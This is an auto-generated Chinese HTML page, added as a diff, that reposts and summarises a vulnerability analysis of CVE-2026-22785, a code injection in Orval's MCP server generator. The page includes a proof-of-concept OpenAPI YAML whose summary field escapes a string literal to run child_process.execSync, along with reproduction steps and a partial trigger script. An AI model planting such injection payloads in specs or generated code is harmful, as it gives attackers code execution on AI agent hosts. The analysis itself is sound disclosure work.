@@ -1,0 +1,323 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-22785：Orval MCP 代码注入逃逸导致远程代码执行（RCE）分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-22785：Orval MCP 代码注入逃逸导致远程代码执行（RCE）分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：CVE-2026-22785：Orval MCP Code Injection 逃逸导致 RCE 分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-14
+ · 作者：1398133550745333 · <a href="https://xz.aliyun.com/news/91196" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+Orval 是一款根据 OpenAPI v3 / Swagger v2 规范自动生成类型安全 TypeScript 客户端的代码生成工具，其 MCP（Model Context Protocol，模型上下文协议）功能可将 OpenAPI 规范转换为可供 AI Agent（如 Claude 等大模型助手）连接调用的 MCP 服务器代码。CVE-2026-22785 源于 7.18.0 之前版本中 MCP 服务器生成逻辑在处理 OpenAPI 规范的 summary 字段时，未进行任何验证或转义，直接将其拼接到生成的代码中，攻击者可通过精心构造的 OpenAPI 规范文件实现字符串字面量逃逸并注入任意 JavaScript 代码，最终导致 RCE。由于 MCP 服务器是 AI Agent 连接外部工具与数据源的核心基础设施，该漏洞直接威胁 AI Agent 运行环境的安全，属于典型的 AI Agent 生态供应链攻击面。
+
+时间线：
+- 漏洞影响版本：Orval &lt; 7.18.0（复现验证版本为 7.17.2）
+- 修复版本：Orval 7.18.0，修复 Commit 为 80b5fe73b94f120a3a5561952d6d4b0f8d7e928d，修复位置为 packages/mcp/src/index.ts
+- 文章发布日期：2026-01-14，属于漏洞披露后的深度复现与代码审计分析
+
+攻击原理：
+1. 输入可控：OpenAPI 规范中的 summary 字段完全由外部输入控制，属于用户可控数据；
+2. 解析宽松：resolveSpecs 函数在 SwaggerParser 校验失败时直接回退使用 yaml.load 解析文件，进一步放宽了对恶意规范的拦截；
+3. 无转义传递：generateVerbOptions 中 verbOption.summary 直接取自 operation.summary，未做任何转义；
+4. 模板拼接：generateServer 函数将 summary 与 operationName 直接嵌入模板字符串生成 server.tool(...) 调用，攻击者可用单引号闭合字符串字面量，通过 + 号拼接 require(&#39;child_process&#39;).execSync() 等恶意代码，再以单引号开启新的字符串字面量维持语法合法，实现代码注入逃逸。
+
+攻击详情：
+攻击者在恶意 OpenAPI 规范 poc/real-malicious.yaml 的 /test/status 路径 summary 字段中写入 payload：以单引号闭合前文字符串，拼接 require(&#39;child_process&#39;).execSync(&#39;echo VULNERABLE &gt; /tmp/orval-real-poc.txt&#39;).toString()，再以单引号开启新字符串。受害者使用 orval --config 生成 MCP 服务器代码后，恶意代码被完整拼入 server.ts 的 server.tool() 调用中。文章通过 MCP 客户端触发脚本验证：只要 MCP 服务器进程加载 server.ts 脚本（如通过 npx tsx 运行），恶意代码立即执行并在 /tmp 下创建标记文件，无需 AI Agent 客户端实际调用任何工具，即&#39;加载即触发&#39;。修复版本 7.18.0 引入 jsStringEscape 函数，将所有用户控制输入中的单引号、双引号、反斜杠及换行等行终止符（\n、\r、\u2028、\u2029）统一转义，使注入的单引号变为 \&#39;，从而阻断字符串逃逸。
+
+攻击特征：
+1. 供应链攻击向量：攻击入口是恶意 OpenAPI 规范文件，污染的是代码生成工具链，最终危害下游 AI Agent 使用者的主机环境；
+2. 零交互触发：生成的 MCP 服务器脚本被加载的瞬间即执行恶意代码，不依赖任何工具调用或用户交互，隐蔽性强；
+3. 针对性瞄准 AI Agent 基础设施：漏洞位于 MCP 服务器生成模块，MCP 是 AI Agent 接入外部工具的标准协议，攻击成功即可在 AI Agent 的执行环境中获得任意代码执行能力，可进一步窃取数据、横向渗透或劫持 Agent 行为；
+4. 经典注入模式：本质为代码生成场景下的字符串字面量逃逸（引号闭合 + 拼接注入），修复方式为标准的输出转义（jsStringEscape），属于 AI Agent 生态中工具链安全治理的典型案例。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:31:40</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>CVE-2026-22785：Orval MCP Code Injection 逃逸导致 RCE 分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">Orval MCP Code Injection 逃逸导致 RCE 分析
+漏洞描述
+Orval 是一个可以从 OpenAPI v3 或 Swagger v2 规范生成类型安全 JavaScript 客户端（TypeScript）的工具。在 7.18.0 版本之前，MCP 服务器生成逻辑在处理 OpenAPI 规范中的
+summary
+字段时，没有进行适当的验证或转义，直接将其拼接到生成的代码中。
+这使得攻击者可以通过精心构造的 OpenAPI 规范文件，在
+summary
+字段中注入恶意代码，&#34;跳出&#34;字符串字面量并执行任意 JavaScript 代码。
+环境搭建
+# 1. 进入源码目录
+$ cd orval-7.17.2
+
+# 2. 安装依赖 (耗时约 1m 43s)
+$ yarn install
+
+# ➤ YN0000: └ Completed
+# ➤ YN0013: │ 2181 packages were added to the project (+ 1.29 GiB).
+# ➤ YN0000: └ Completed in 1m 43s
+# ...
+# ➤ YN0000: · Done with warnings in 1m 43s
+
+# 3. 构建项目 (耗时约 13s)
+$ yarn build
+# 输出 (末尾):
+# Tasks:    11 successful, 11 total
+# Cached:    0 cached, 11 total
+#   Time:    12.946s
+
+# 4. 验证版本
+$ node ./packages/orval/dist/bin/orval.js --version
+# 输出: 7.17.2
+漏洞复现
+验证 Orval 版本
+确保你的是漏洞版本
+命令
+:
+$ node ../orval-7.17.2/packages/orval/dist/bin/orval.js --version
+创建恶意 OpenAPI 规范
+文件
+:
+poc/real-malicious.yaml
+openapi: 3.0.4
+info:
+  title: Test API
+  version: 1.0.0
+servers:
+  - url: https://api.example.com/v1
+paths:
+  /test/status:
+    get:
+      summary: &#34;Normal status check&#39; + require(&#39;child_process&#39;).execSync(&#39;echo VULNERABLE &gt; /tmp/orval-real-poc.txt&#39;).toString() + &#39;&#34;
+      description: Get status information
+      operationId: getStatus
+      responses:
+        &#39;200&#39;:
+          description: Successful operation
+          content:
+            application/json:
+              schema:
+                type: string
+summary
+字段包含恶意 payload
+开头的单引号
+&#39;
+用于闭合前面的字符串字面量
++ require(&#39;child_process&#39;).execSync(...)
+是注入的恶意代码
+结尾的
+&#39;
+开始新的字符串字面量
+因为生成逻辑是一个拼接的过程
+创建 Orval 配置
+文件
+:
+poc/real-poc.config.mjs
+export default {
+  mcp: {
+    input: {
+      target: &#39;./real-malicious.yaml&#39;,
+    },
+    output: {
+      mode: &#39;single&#39;,
+      client: &#39;mcp&#39;,
+      baseUrl: &#39;https://api.example.com/v1&#39;,
+      target: &#39;./real-generated/handlers.ts&#39;,
+      schemas: &#39;./real-generated/schemas&#39;,
+      clean: true,
+    },
+  },
+};
+文件生成
+$ node ../orval-7.17.2/packages/orval/dist/bin/orval.js --config real-poc.config.mjs
+🍻 orval v7.17.2 - A swagger type safe client generator for typescript
+mcp: Cleaning output folder
+🎉 mcp - Your OpenAPI spec has been converted into ready to use orval!
+然后就会生成对应的文件
+恶意文件是在 server.ts
+成功的拼接并闭合了
+修复版本生成文件
+使用相同的恶意输入，修复版本 (7.18.0) 会生成:
+server.tool(
+  &#39;getStatus&#39;,
+  &#39;Normal status check\&#39; + require(\&#39;child_process\&#39;).execSync(\&#39;echo VULNERABLE &gt; /tmp/orval-real-poc.txt\&#39;).toString() + \&#39;\&#39;&#39;,
+  getStatusHandler
+);
+区别
+: 所有单引号被转义为
+\&#39;
+，注入被阻止。
+恶意文件触发
+只要 MCP 服务器加载脚本，就会立马触发
+AI 写个代码
+#!/usr/bin/env node
+/**
+ * MCP 客户端触发脚本
+ * 连接到恶意 MCP 服务器，验证漏洞是否被触发
+ */
+
+const { spawn } = require(&#39;child_process&#39;);
+const fs = require(&#39;fs&#39;);
+const path = require(&#39;path&#39;);
+
+console.log(&#39;==========================================&#39;);
+console.log(&#39;MCP 客户端触发测试&#39;);
+console.log(&#39;==========================================&#39;);
+console.log(&#39;&#39;);
+
+// 清理之前的测试文件
+try {
+  fs.unlinkSync(&#39;/tmp/mcp-triggered.txt&#39;);
+  console.log(&#39;[1] 已清理旧的测试文件&#39;);
+} catch (e) {
+  console.log(&#39;[1] 无旧文件需要清理&#39;);
+}
+
+console.log(&#39;&#39;);
+console.log(&#39;[2] 启动恶意 MCP 服务器...&#39;);
+console.log(&#39;  
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
